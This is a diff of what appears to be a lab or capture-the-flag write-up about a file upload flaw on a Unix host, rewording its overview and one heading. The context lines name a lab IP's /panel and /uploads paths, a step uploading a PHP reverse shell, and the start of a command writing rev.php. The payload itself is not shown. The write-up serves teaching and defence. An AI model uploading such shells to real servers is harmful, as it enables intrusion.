@@ -7,7 +7,7 @@
 
 ## Report overview
 
-The observations in this case inform a review of Unix host privilege boundaries and file upload validation and storage isolation.
+This case documents a file upload feature and later observations on the Unix host. The main review points are file validation, storage isolation and host privileges.
 
 ## Defensive takeaways
 
@@ -63,7 +63,7 @@ http://10.128.129.128/panel
 http://10.128.129.128/uploads
 ```
 
-### When we navigate to /panel/ there is an option to upload files 
+### The `/panel/` page offers file uploads
 ### We upload a PHP reverse shell
 ```bash
 cat > rev.php << 'EOF'
